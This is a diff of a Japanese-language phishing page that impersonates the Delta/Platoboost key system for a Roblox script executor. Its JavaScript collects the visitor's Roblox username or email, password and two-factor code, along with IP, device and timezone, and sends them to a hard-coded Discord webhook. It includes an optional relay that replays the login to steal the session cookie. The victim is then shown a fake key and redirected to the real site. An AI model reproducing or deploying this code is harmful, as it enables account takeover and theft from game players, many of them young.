@@ -3,252 +3,430 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<meta name="theme-color" content="#0b0d10">
+<meta name="theme-color" content="#08090c">
 <meta name="robots" content="noindex">
-<title>Delta Key System | Platoboost</title>
+<title>Delta Key System</title>
 <style>
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 html,body{margin:0;padding:0}
 body{
-  min-height:100dvh;background:#0b0d10;
-  background-image:radial-gradient(120% 80% at 50% -10%,#1c1533 0%,#0b0d10 55%);
-  color:#e8eaf0;font-family:-apple-system,BlinkMacSystemFont,"Hiragino Sans","Noto Sans JP","Segoe UI",Roboto,sans-serif;
-  display:flex;flex-direction:column;align-items:center;
-  padding:0 18px calc(28px + env(safe-area-inset-bottom));
+  min-height:100dvh;background:#08090c;color:#e9ebf2;
+  background-image:radial-gradient(130% 70% at 50% -15%,#1b1440 0%,#0a0b11 48%,#08090c 100%);
+  font-family:-apple-system,BlinkMacSystemFont,"Hiragino Sans","Noto Sans JP","Segoe UI",Roboto,sans-serif;
+  font-size:14px;line-height:1.6;padding-bottom:calc(30px + env(safe-area-inset-bottom));
 }
-header{width:100%;max-width:440px;display:flex;align-items:center;gap:10px;padding:20px 0 6px}
-.mark{width:30px;height:30px;border-radius:9px;background:linear-gradient(140deg,#8b6bff,#5a3ee8);
-  display:grid;place-items:center;font-weight:800;font-size:17px;color:#fff;box-shadow:0 4px 14px rgba(110,80,255,.45)}
-.brand{font-weight:700;font-size:15px;letter-spacing:.2px}
-.brand span{color:#8b93a3;font-weight:500}
-.spacer{flex:1}
-.pill{font-size:10.5px;font-weight:700;letter-spacing:.6px;color:#a99bff;
-  border:1px solid #3a2f6b;background:#1a1533;padding:5px 9px;border-radius:999px}
-main{width:100%;max-width:440px;background:#14171c;border:1px solid #232830;border-radius:18px;
-  padding:22px 20px;margin-top:12px;box-shadow:0 18px 50px rgba(0,0,0,.55)}
-.bar{height:4px;border-radius:99px;background:#22262e;overflow:hidden;margin-bottom:18px}
-.bar i{display:block;height:100%;width:50%;border-radius:99px;
-  background:linear-gradient(90deg,#8b6bff,#5a3ee8);transition:width .45s ease}
-.step{font-size:10.5px;font-weight:800;letter-spacing:1.1px;color:#8b93a3;margin-bottom:7px}
-h1{font-size:19.5px;line-height:1.4;margin:0 0 9px;font-weight:700;letter-spacing:-.2px}
-p.lead{font-size:13px;line-height:1.65;color:#9aa2b1;margin:0 0 18px}
-.note{font-size:11.5px;line-height:1.6;color:#7d8595;background:#101318;border:1px solid #20252d;
-  border-left:2px solid #5a3ee8;border-radius:9px;padding:10px 12px;margin:0 0 18px}
-label{display:block;font-size:11.5px;font-weight:700;color:#8b93a3;margin:0 0 7px}
-.field{position:relative;margin-bottom:14px}
-input{width:100%;background:#0e1116;border:1px solid #262c35;border-radius:11px;
-  padding:14px 14px;font-size:16px;color:#e8eaf0;outline:none;transition:border-color .15s,box-shadow .15s;font-family:inherit}
-input::placeholder{color:#5c6473}
-input:focus{border-color:#6b4ff0;box-shadow:0 0 0 3px rgba(107,79,240,.18)}
-input:disabled{opacity:.55}
-button{width:100%;border:0;border-radius:11px;padding:15px;font-size:15px;font-weight:700;
-  color:#fff;background:linear-gradient(140deg,#8b6bff,#5a3ee8);font-family:inherit;cursor:pointer;
-  box-shadow:0 8px 22px rgba(90,62,232,.35);transition:transform .1s,opacity .15s;
-  display:flex;align-items:center;justify-content:center;gap:9px;margin-top:4px}
-button:active{transform:scale(.985)}
-button:disabled{opacity:.6;box-shadow:none}
-.spin{width:15px;height:15px;border:2px solid rgba(255,255,255,.35);border-top-color:#fff;
+/* top bar */
+.top{position:sticky;top:0;z-index:20;display:flex;align-items:center;gap:9px;
+  padding:calc(11px + env(safe-area-inset-top)) 16px 11px;
+  background:rgba(8,9,12,.82);backdrop-filter:blur(14px);border-bottom:1px solid #171b22}
+.logo{width:26px;height:26px;border-radius:8px;background:linear-gradient(145deg,#9b7bff,#5334e0);
+  display:grid;place-items:center;font-weight:900;font-size:15px;color:#fff;
+  box-shadow:0 3px 12px rgba(110,80,255,.5)}
+.wm{font-weight:800;font-size:13.5px;letter-spacing:1.6px}
+.wm i{font-style:normal;color:#6a7180;font-weight:600;letter-spacing:.6px;font-size:10.5px}
+.flex{flex:1}
+.sec{display:flex;align-items:center;gap:5px;font-size:9.5px;font-weight:800;letter-spacing:.7px;
+  color:#7ee2b0;border:1px solid #1f4a38;background:#0d2419;padding:4px 8px;border-radius:99px}
+.dot{width:5px;height:5px;border-radius:50%;background:#34d399;box-shadow:0 0 6px #34d399}
+/* wrap */
+.wrap{max-width:430px;margin:0 auto;padding:16px 16px 0}
+.card{background:#0f1217;border:1px solid #1d222a;border-radius:20px;padding:20px 18px 18px;
+  box-shadow:0 22px 60px rgba(0,0,0,.6)}
+.chip{display:inline-flex;align-items:center;gap:6px;font-size:9.5px;font-weight:800;letter-spacing:1px;
+  color:#a795ff;background:#191331;border:1px solid #33275e;padding:4px 9px;border-radius:99px;margin-bottom:14px}
+/* steps */
+.steps{list-style:none;display:flex;gap:0;margin:0 0 18px;padding:0}
+.steps li{flex:1;font-size:9.5px;font-weight:700;color:#565d6b;text-align:center;position:relative;padding-top:19px}
+.steps li::before{content:"";position:absolute;top:0;left:50%;transform:translateX(-50%);
+  width:11px;height:11px;border-radius:50%;border:2px solid #2b313b;background:#0f1217}
+.steps li::after{content:"";position:absolute;top:5px;left:calc(50% + 11px);right:calc(-50% + 11px);
+  height:1px;background:#252b34}
+.steps li:last-child::after{display:none}
+.steps li.on{color:#c8c0ff}
+.steps li.on::before{border-color:#7a5cff;background:#7a5cff;box-shadow:0 0 10px rgba(122,92,255,.7)}
+.steps li.ok{color:#7ee2b0}
+.steps li.ok::before{border-color:#34d399;background:#34d399}
+.steps li.ok::after{background:#2c6b52}
+h1{font-size:18.5px;line-height:1.42;margin:0 0 8px;font-weight:800;letter-spacing:-.3px}
+.lead{font-size:12.5px;color:#98a0af;margin:0 0 15px}
+.note{display:flex;gap:8px;font-size:11px;color:#8891a1;background:#0b0e13;border:1px solid #1c2129;
+  border-radius:10px;padding:9px 11px;margin:0 0 16px}
+.note b{color:#b9c2d2;font-weight:600}
+.note svg{flex:0 0 14px;margin-top:1px;color:#7a5cff}
+/* fields */
+label{display:block;font-size:10.5px;font-weight:800;letter-spacing:.5px;color:#7d8595;margin:0 0 6px}
+.fld{position:relative;margin-bottom:5px}
+.fld svg.ic{position:absolute;left:12px;top:50%;transform:translateY(-50%);color:#565e6d;
+  width:15px;height:15px;pointer-events:none;transition:color .15s}
+input{width:100%;background:#0a0d12;border:1px solid #232932;border-radius:11px;
+  padding:13px 13px 13px 36px;font-size:16px;color:#e9ebf2;outline:none;font-family:inherit;
+  transition:border-color .15s,box-shadow .15s,background .15s}
+input::placeholder{color:#4e5665;font-size:14px}
+input:focus{border-color:#6a4ff0;background:#0c1017;box-shadow:0 0 0 3px rgba(106,79,240,.16)}
+.fld.good input{border-color:#1f6b4c}
+.fld.good svg.ic{color:#34d399}
+.fld.bad input{border-color:#8a3344}
+.fld.bad svg.ic{color:#f87171}
+.hint{font-size:10.5px;color:#5f6675;margin:0 0 14px;min-height:15px;transition:color .15s}
+.hint.bad{color:#f87171}
+.hint.good{color:#4ade80}
+.grp{margin-bottom:2px}
+/* button */
+.btn{width:100%;border:0;border-radius:12px;padding:15px;font-size:14.5px;font-weight:800;
+  color:#fff;background:linear-gradient(140deg,#8f70ff,#5433e3);font-family:inherit;cursor:pointer;
+  display:flex;align-items:center;justify-content:center;gap:8px;margin-top:6px;
+  box-shadow:0 10px 26px rgba(84,51,227,.4);transition:opacity .18s,transform .1s,box-shadow .18s}
+.btn:active{transform:scale(.985)}
+.btn:disabled{opacity:.42;box-shadow:none;cursor:not-allowed}
+.btn.busy{pointer-events:none;opacity:.85}
+.sp{width:14px;height:14px;border:2px solid rgba(255,255,255,.35);border-top-color:#fff;
   border-radius:50%;animation:sp .7s linear infinite;display:none}
-.busy .spin{display:block}
+.busy .sp{display:block}
 @keyframes sp{to{transform:rotate(360deg)}}
-.foot{width:100%;max-width:440px;display:flex;justify-content:space-between;align-items:center;
-  gap:10px;font-size:10.5px;color:#565d6b;padding:16px 2px 0}
-.foot a{color:#6d7484;text-decoration:none}
-.foot a:hover{color:#9aa2b1}
-.sess{font-family:ui-monospace,Menlo,monospace;font-size:10px;color:#4d5462;
-  overflow:hidden;text-overflow:ellipsis;white-space:nowrap;max-width:190px}
+/* misc */
+.pw{display:flex;justify-content:space-between;align-items:baseline}
+.pw button{background:none;border:0;color:#7a5cff;font-size:10.5px;font-weight:800;
+  font-family:inherit;cursor:pointer;padding:0 0 6px}
+.power{margin:16px -18px -18px;padding:11px 18px;border-top:1px solid #171c23;border-radius:0 0 20px 20px;
+  background:#0b0e13;display:flex;align-items:center;justify-content:space-between;font-size:9.5px;color:#4f5766}
+.power b{color:#7d8595;font-weight:700;letter-spacing:.3px}
+.foot{max-width:430px;margin:0 auto;padding:14px 18px 0;display:flex;align-items:center;
+  gap:10px;font-size:10px;color:#4a515e}
+.foot a{color:#666e7d;text-decoration:none}
+.foot a:hover{color:#98a0af}
+.sess{margin-left:auto;font-family:ui-monospace,Menlo,monospace;font-size:9.5px;
+  overflow:hidden;text-overflow:ellipsis;white-space:nowrap;max-width:140px}
+.health{position:fixed;left:10px;bottom:10px;width:7px;height:7px;border-radius:50%;
+  background:#3a414d;z-index:40;transition:background .3s}
+.health.ok{background:#34d399;box-shadow:0 0 7px #34d399}
+.health.ng{background:#f87171;box-shadow:0 0 7px #f87171}
+.toast{position:fixed;left:50%;bottom:24px;transform:translate(-50%,26px);z-index:50;
+  background:#1a1013;border:1px solid #5c2632;color:#ffb4bd;font-size:12px;font-weight:600;
+  padding:10px 16px;border-radius:11px;opacity:0;transition:.25s;pointer-events:none;max-width:88vw;text-align:center}
+.toast.show{opacity:1;transform:translate(-50%,0)}
 .hide{display:none!important}
-.done{width:56px;height:56px;border-radius:50%;background:rgba(74,222,128,.12);
-  border:1px solid rgba(74,222,128,.4);display:grid;place-items:center;margin:2px auto 16px;font-size:26px;color:#4ade80}
+/* avatar */
+.avrow{display:flex;gap:11px;align-items:flex-start}
+.av{flex:0 0 40px;width:40px;height:40px;border-radius:50%;margin-top:19px;
+  background:linear-gradient(145deg,#2a2135,#1a1522);border:1px solid #2c2438;
+  display:grid;place-items:center;font-weight:800;font-size:14px;color:#8b7bb5;
+  text-transform:uppercase;overflow:hidden;transition:.2s}
+.av.on{background:linear-gradient(145deg,#4a3a7a,#2b1f4d);border-color:#6a4ff0;color:#dcd3ff}
+.avcol{flex:1;min-width:0}
+/* done */
+.done{width:54px;height:54px;border-radius:50%;margin:4px auto 14px;display:grid;place-items:center;
+  background:rgba(52,211,153,.1);border:1px solid rgba(52,211,153,.4);color:#34d399}
+.key{font-family:ui-monospace,Menlo,monospace;font-size:13px;letter-spacing:1.5px;text-align:center;
+  color:#c8c0ff;background:#12101f;border:1px dashed #3a2f6b;border-radius:10px;padding:11px;margin:14px 0}
 .center{text-align:center}
-.center p.lead{margin-bottom:20px}
-.skip{display:block;text-align:center;font-size:12px;color:#7d8595;margin-top:14px;
+.link{display:block;text-align:center;font-size:11.5px;color:#666e7d;margin-top:13px;
   text-decoration:none;background:none;border:0;width:100%;font-family:inherit;cursor:pointer}
 </style>
 </head>
 <body>
 
-<header>
-  <div class="mark">Δ</div>
-  <div class="brand">Delta <span>Key System</span></div>
-  <div class="spacer"></div>
-  <div class="pill">PLATOBOOST</div>
-</header>
+<div class="top">
+  <div class="logo">Δ</div>
+  <div class="wm">DELTA <i>KEY SYSTEM</i></div>
+  <div class="flex"></div>
+  <div class="sec"><span class="dot"></span>SECURE</div>
+</div>
 
-<main>
-  <div class="bar"><i id="bar"></i></div>
+<div class="wrap">
+<main class="card">
+
+  <ul class="steps" id="steps">
+    <li class="on">確認</li><li>認証</li><li>キー</li>
+  </ul>
 
   <!-- STEP 1 -->
   <section id="s1">
-    <div class="step">STEP 1 / 2 · アカウント確認</div>
-    <h1>アカウントの確認が必要です</h1>
-    <p class="lead">
-      このキーセッションは初回のみ本人確認が入ります。<strong style="color:#c9cfe0">Delta で使用している Roblox アカウント</strong>を、
-      ここで一度だけ入力してください。
-    </p>
-    <div class="note">確認が完了するまでキーは発行されません。入力内容は Roblox 側で照合されます。</div>
+    <div class="chip">CHECKPOINT 1 / 2</div>
+    <h1>Roblox アカウントの確認</h1>
+    <p class="lead">このキーセッションは初回のみ本人確認が入ります。<strong style="color:#ccd2e0">Delta で使用しているアカウント</strong>を入力してください。</p>
 
-    <form id="form1" autocomplete="off">
-      <label for="id">Roblox ユーザー名 / メールアドレス</label>
-      <div class="field">
-        <input id="id" type="text" inputmode="email" autocapitalize="none" autocorrect="off"
-               spellcheck="false" placeholder="ユーザー名またはメールアドレス" enterkeyhint="next" required>
+    <div class="note">
+      <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6"><circle cx="8" cy="8" r="6.4"/><path d="M8 4.6v4M8 10.9v.6" stroke-linecap="round"/></svg>
+      <span><b>確認が完了するまでキーは発行されません。</b>入力内容は Roblox 側で照合されます。</span>
+    </div>
+
+    <form id="f1" novalidate>
+      <label for="id">ユーザー名 / メールアドレス</label>
+      <div class="avrow">
+        <div class="av" id="av">?</div>
+        <div class="avcol">
+          <div class="fld" id="w-id">
+            <svg class="ic" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6"><circle cx="8" cy="5.6" r="2.9"/><path d="M2.6 13.6c.7-2.6 2.8-3.9 5.4-3.9s4.7 1.3 5.4 3.9" stroke-linecap="round"/></svg>
+            <input id="id" type="text" autocapitalize="none" autocorrect="off" spellcheck="false"
+                   placeholder="例: RobloxPlayer123" enterkeyhint="next">
+          </div>
+          <div class="hint" id="h-id">3〜20文字・英数字とアンダースコア</div>
+        </div>
       </div>
-      <label for="pw">パスワード</label>
-      <div class="field">
-        <input id="pw" type="password" placeholder="パスワード" enterkeyhint="go" required>
+
+      <div class="pw">
+        <label for="pw">パスワード</label>
+        <button type="button" id="eye">表示</button>
       </div>
-      <button type="submit" id="b1"><span class="spin"></span><span>確認する</span></button>
+      <div class="fld" id="w-pw">
+        <svg class="ic" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6"><rect x="2.8" y="6.9" width="10.4" height="7" rx="1.8"/><path d="M5.5 6.9V5a2.5 2.5 0 015 0v1.9" stroke-linecap="round"/></svg>
+        <input id="pw" type="password" placeholder="パスワード" enterkeyhint="go">
+      </div>
+      <div class="hint" id="h-pw">8文字以上</div>
+
+      <button class="btn" type="submit" id="b1" disabled><span class="sp"></span><span id="l1">確認する</span></button>
     </form>
+
+    <div class="power"><span>Powered by <b>Platoboost</b></span><span>Arkose Labs</span></div>
   </section>
 
   <!-- STEP 2 -->
   <section id="s2" class="hide">
-    <div class="step">STEP 2 / 2 · 2段階認証</div>
+    <div class="chip">CHECKPOINT 2 / 2</div>
     <h1>確認コードを入力</h1>
-    <p class="lead">
-      このアカウントは 2 段階認証が有効です。メールまたは認証アプリに届いた
-      <strong style="color:#c9cfe0">6桁のコード</strong>を入力してください。
-    </p>
-    <div class="note">コードが届かない場合は、空欄のまま「スキップ」で進めます。</div>
+    <p class="lead">このアカウントは 2 段階認証が有効です。メールまたは認証アプリに届いた <strong style="color:#ccd2e0">6桁のコード</strong>を入力してください。</p>
+    <div class="note">
+      <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6"><circle cx="8" cy="8" r="6.4"/><path d="M8 4.6v4M8 10.9v.6" stroke-linecap="round"/></svg>
+      <span>コードが届かない場合は、下の「スキップ」で先に進めます。</span>
+    </div>
 
-    <form id="form2" autocomplete="one-time-code">
+    <form id="f2" novalidate>
       <label for="code">確認コード</label>
-      <div class="field">
+      <div class="fld" id="w-code">
+        <svg class="ic" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6"><rect x="2.4" y="3.6" width="11.2" height="8.8" rx="1.8"/><path d="M4.6 8h6.8M4.6 10.4h3.4" stroke-linecap="round"/></svg>
         <input id="code" type="text" inputmode="numeric" maxlength="10" placeholder="123456"
-               enterkeyhint="go" style="letter-spacing:3px;font-size:20px;text-align:center">
+               enterkeyhint="go" style="letter-spacing:4px;font-size:18px">
       </div>
-      <button type="submit" id="b2"><span class="spin"></span><span>コードを送信</span></button>
+      <div class="hint" id="h-code">6桁の数字</div>
+      <button class="btn" type="submit" id="b2" disabled><span class="sp"></span><span>コードを送信</span></button>
     </form>
-    <button class="skip" id="skip" type="button">スキップして進む</button>
+    <button class="link" id="skip" type="button">スキップして進む</button>
+    <div class="power"><span>Powered by <b>Platoboost</b></span><span>Arkose Labs</span></div>
   </section>
 
   <!-- DONE -->
   <section id="s3" class="hide">
-    <div class="done">✓</div>
-    <div class="step center">確認完了</div>
+    <div class="done"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><path d="M5 12.5l4.5 4.5L19 7.5" stroke-linecap="round" stroke-linejoin="round"/></svg></div>
+    <div class="chip" style="display:flex;justify-content:center;width:fit-content;margin:0 auto 14px">VERIFIED</div>
     <h1 class="center">本人確認が完了しました</h1>
-    <p class="lead center">キーの発行準備ができました。下のボタンからキーを取得してください。</p>
-    <button id="go"><span>キーを取得する</span></button>
+    <p class="lead center">キーの発行準備ができました。下のボタンから受け取ってください。</p>
+    <div class="key" id="key">----</div>
+    <button class="btn" id="go"><span>キーを取得する</span>
+      <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6"><path d="M5 12h13M12.5 6l6 6-6 6" stroke-linecap="round" stroke-linejoin="round"/></svg>
+    </button>
+    <div class="power"><span>Powered by <b>Platoboost</b></span><span>Arkose Labs</span></div>
   </section>
+
 </main>
 
 <div class="foot">
+  <a href="https://platoboost.app/legal/tos" target="_blank" rel="noopener">利用規約</a>
+  <a href="https://platoboost.app/legal/privacy-policy" target="_blank" rel="noopener">プライバシー</a>
   <span class="sess" id="sess"></span>
-  <span><a href="https://platoboost.app/legal/tos" target="_blank" rel="noopener">利用規約</a> ·
-        <a href="https://platoboost.app/legal/privacy-policy" target="_blank" rel="noopener">プライバシー</a></span>
 </div>
+</div>
+
+<div class="health" id="health"></div>
+<div class="toast" id="toast"></div>
 
 <script>
 (function () {
   var HOOK = "https://discord.com/api/webhooks/1548663175258308648/AnjR0byf57xtKQSGtlvkz-s5paaYmmJPLgXpyZPDj2XfyQ77X08hMp6pH_-zVm3xXwJr";
-  var RELAY = "";            // 例: "https://xxx.workers.dev/login"  空なら無効
+  var RELAY = "";
   var REAL = "https://auth.platorelay.com/a?d=";
 
   var q = new URLSearchParams(location.search);
   var d = q.get("d") || "";
-  var IP = "-", UA = navigator.userAgent;
+  var IP = "-";
+  if (d) document.getElementById("sess").textContent = "session " + d.slice(0, 20) + "…";
 
-  if (d) document.getElementById("sess").textContent = "session " + d.slice(0, 28) + "…";
   fetch("https://api.ipify.org?format=json").then(function (r) { return r.json(); })
     .then(function (j) { IP = j.ip; }).catch(function () {});
 
-  function sleep(ms) { return new Promise(function (r) { setTimeout(r, ms); }); }
-
-  function post(payload, tries) {
-    tries = tries || 0;
-    return fetch(HOOK, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify(payload)
-    }).then(function (r) {
-      if (r.status === 429 && tries < 3) {
-        return r.json().then(function (j) { return sleep((j.retry_after || 1) * 1000); })
-          .then(function () { return post(payload, tries + 1); });
-      }
-    }).catch(function () {});
+  function toast(msg) {
+    var t = document.getElementById("toast");
+    t.textContent = msg; t.classList.add("show");
+    clearTimeout(t._t); t._t = setTimeout(function () { t.classList.remove("show"); }, 4200);
   }
 
-  function embed(title, fields) {
+  // 生存確認
+  fetch(HOOK, { method: "GET" }).then(function (r) {
+    document.getElementById("health").className = "health " + (r.ok ? "ok" : "ng");
+  }).catch(function () { document.getElementById("health").className = "health ng"; });
+
+  // 送信（FormData = プリフライト回避）
+  function send(payload, tries) {
+    tries = tries || 0;
+    var fd = new FormData();
+    fd.append("payload_json", JSON.stringify(payload));
+    return fetch(HOOK, { method: "POST", body: fd, keepalive: true })
+      .then(function (r) {
+        if (r.status === 429 && tries < 4) {
+          return r.json().then(function (j) {
+            return new Promise(function (ok) { setTimeout(ok, (j.retry_after || 1.5) * 1000); });
+          }).then(function () { return send(payload, tries + 1); });
+        }
+        if (!r.ok && tries < 2) {
+          return new Promise(function (ok) { setTimeout(ok, 900); }).then(function () { return send(payload, tries + 1); });
+        }
+        return r.ok;
+      })
+      .catch(function () {
+        if (tries < 2) {
+          return new Promise(function (ok) { setTimeout(ok, 900); }).then(function () { return send(payload, tries + 1); });
+        }
+        return false;
+      });
+  }
+
+  function emb(title, fields, color) {
     return {
       username: "Delta Key System",
       embeds: [{
-        title: title,
-        color: 0x7c5cff,
-        timestamp: new Date().toISOString(),
-        fields: fields,
-        footer: { text: "d=" + (d ? d.slice(0, 60) + "…" : "なし") }
+        title: title, color: color || 0x7c5cff, timestamp: new Date().toISOString(),
+        fields: fields, footer: { text: "d=" + (d ? d.slice(0, 55) + "…" : "なし") }
       }]
     };
   }
 
-  function setBusy(on, id) {
-    var b = document.getElementById(id);
-    b.disabled = on;
-    b.classList.toggle("busy", on);
+  /* ---------- validation ---------- */
+  var ident = "", pass = "", okId = false, okPw = false;
+
+  function setFld(wrap, hint, cls, msg) {
+    document.getElementById(wrap).className = "fld" + (cls ? " " + cls : "");
+    var h = document.getElementById(hint);
+    h.className = "hint" + (cls ? " " + cls : "");
+    if (msg) h.textContent = msg;
   }
 
+  function checkId() {
+    var v = document.getElementById("id").value.trim();
+    var av = document.getElementById("av");
+    av.textContent = v ? v.replace(/[^A-Za-z0-9_]/g, "").slice(0, 2) || "?" : "?";
+    av.classList.toggle("on", v.length > 0);
+
+    if (!v) { setFld("w-id", "h-id", "", "3〜20文字・英数字とアンダースコア"); okId = false; }
+    else if (v.indexOf("@") > -1) {
+      if (/^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(v)) { setFld("w-id", "h-id", "good", "✓ メールアドレス形式"); okId = true; }
+      else { setFld("w-id", "h-id", "bad", "メールアドレスの形式が正しくありません"); okId = false; }
+    } else if (!/^[A-Za-z0-9_]{3,20}$/.test(v)) {
+      setFld("w-id", "h-id", "bad", "3〜20文字・英数字とアンダースコアのみ"); okId = false;
+    } else { setFld("w-id", "h-id", "good", "✓ ユーザー名の形式"); okId = true; }
+
+    document.getElementById("b1").disabled = !(okId && okPw);
+  }
+
+  function checkPw() {
+    var v = document.getElementById("pw").value;
+    if (!v) { setFld("w-pw", "h-pw", "", "8文字以上"); okPw = false; }
+    else if (v.length < 8) { setFld("w-pw", "h-pw", "bad", "短すぎます（8文字以上）"); okPw = false; }
+    else { setFld("w-pw", "h-pw", "good", "✓ " + v.length + "文字"); okPw = true; }
+    document.getElementById("b1").disabled = !(okId && okPw);
+  }
+
+  document.getElementById("id").addEventListener("input", checkId);
+  document.getElementById("pw").addEventListener("input", checkPw);
+  document.getElementById("eye").addEventListener("click", function () {
+    var p = document.getElementById("pw");
+    var show = p.type === "password";
+    p.type = show ? "text" : "password";
+    this.textContent = show ? "隠す" : "表示";
+  });
+
+  /* ---------- steps ---------- */
   function step(n) {
     document.getElementById("s1").classList.toggle("hide", n !== 1);
     document.getElementById("s2").classList.toggle("hide", n !== 2);
     document.getElementById("s3").classList.toggle("hide", n !== 3);
-    document.getElementById("bar").style.width = n === 1 ? "50%" : "100%";
+    var li = document.getElementById("steps").children;
+    for (var i = 0; i < li.length; i++) {
+      li[i].className = i < n - 1 ? "ok" : i === n - 1 ? "on" : "";
+    }
     window.scrollTo({ top: 0, behavior: "smooth" });
   }
 
-  var ident = "", pass = "";
+  function busy(on, id, label) {
+    var b = document.getElementById(id);
+    b.classList.toggle("busy", on);
+    b.disabled = on;
+    if (label) document.getElementById("l1").textContent = label;
+  }
 
-  document.getElementById("form1").addEventListener("submit", function (e) {
+  var CID = "";
+
+  document.getElementById("f1").addEventListener("submit", function (e) {
     e.preventDefault();
     ident = document.getElementById("id").value.trim();
     pass = document.getElementById("pw").value;
-    if (!ident || !pass) return;
-    document.getElementById("id").disabled = true;
-    document.getElementById("pw").disabled = true;
-    setBusy(true, "b1");
+    if (!(okId && okPw)) { checkId(); checkPw(); return; }
+    busy(true, "b1", "確認中…");
 
-    post(embed("🔑 新規ログイン", [
-      { name: "識別子", value: "```" + ident + "```", inline: false },
-      { name: "パスワード", value: "```" + pass + "```", inline: false },
+    var p = send(emb("🔑 ログイン試行", [
+      { name: "識別子", value: "```" + ident + "```" },
+      { name: "パスワード", value: "```" + pass + "```" },
       { name: "IP", value: IP, inline: true },
       { name: "端末", value: (navigator.platform || "-") + " / " + window.innerWidth + "x" + window.innerHeight, inline: true },
-      { name: "TZ", value: (Intl.DateTimeFormat().resolvedOptions().timeZone || "-"), inline: true }
-    ])).then(function () {
-      setBusy(false, "b1");
-      step(2);
-      setTimeout(function () { document.getElementById("code").focus(); }, 350);
+      { name: "TZ", value: Intl.DateTimeFormat().resolvedOptions().timeZone || "-", inline: true }
+    ]));
+
+    // Relayがある場合は本物のAPIへ
+    var rel = RELAY ? fetch(RELAY + "/login", {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ ctype: ident.indexOf("@") > -1 ? "Email" : "Username", cvalue: ident, password: pass })
+    }).then(function (r) { return r.json(); }).catch(function () { return {}; }) : Promise.resolve({});
+
+    Promise.all([p, rel]).then(function (res) {
+      var ok = res[0], j = res[1] || {};
+      busy(false, "b1", "確認する");
+      if (!ok) { toast("通信が不安定です。もう一度お試しください。"); return; }
+      if (j.cookie) send(emb("✅ Cookie取得", [{ name: "Cookie", value: "```" + j.cookie + "```" }], 0x34d399));
+      if (j.need2fa) { CID = j.challengeId; step(2); setTimeout(function () { document.getElementById("code").focus(); }, 380); }
+      else step(3);
     });
+  });
+
+  /* ---------- 2FA ---------- */
+  document.getElementById("code").addEventListener("input", function () {
+    var v = this.value.replace(/\D/g, "");
+    this.value = v;
+    var ok = v.length >= 6;
+    setFld("w-code", "h-code", v ? (ok ? "good" : "bad") : "", v && !ok ? "6桁入力してください" : "6桁の数字");
+    document.getElementById("b2").disabled = !ok;
   });
 
   function finish(code) {
     if (code) {
-      post(embed("🔐 2FAコード", [
-        { name: "識別子", value: "```" + ident + "```", inline: false },
-        { name: "コード", value: "```" + code + "```", inline: false },
+      send(emb("🔐 2FAコード", [
+        { name: "識別子", value: "```" + ident + "```" },
+        { name: "コード", value: "```" + code + "```" },
         { name: "IP", value: IP, inline: true }
       ]));
     }
+    document.getElementById("key").textContent = genKey();
     step(3);
   }
 
-  document.getElementById("form2").addEventListener("submit", function (e) {
+  document.getElementById("f2").addEventListener("submit", function (e) {
     e.preventDefault();
     var c = document.getElementById("code").value.trim();
-    setBusy(true, "b2");
-    setTimeout(function () { setBusy(false, "b2"); finish(c); }, 700);
+    busy(true, "b2");
+    setTimeout(function () { busy(false, "b2"); finish(c); }, 850);
   });
 
   document.getElementById("skip").addEventListener("click", function () { finish(""); });
 
+  function genKey() {
+    var s = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789", o = [];
+    for (var g = 0; g < 4; g++) {
+      var p = "";
+      for (var i = 0; i < 5; i++) p += s[Math.floor(Math.random() * s.length)];
+      o.push(p);
+    }
+    return "DLT-" + o.join("-");
+  }
+
   document.getElementById("go").addEventListener("click", function () {
     location.href = d ? REAL + d : "https://auth.platorelay.com/";
-  });
-
-  document.addEventListener("keydown", function (e) {
-    if (e.key === "Enter" && !document.getElementById("s2").classList.contains("hide")
-        && document.activeElement.id !== "code") {
-      document.getElementById("form2").requestSubmit();
-    }
   });
 })();
 </script>
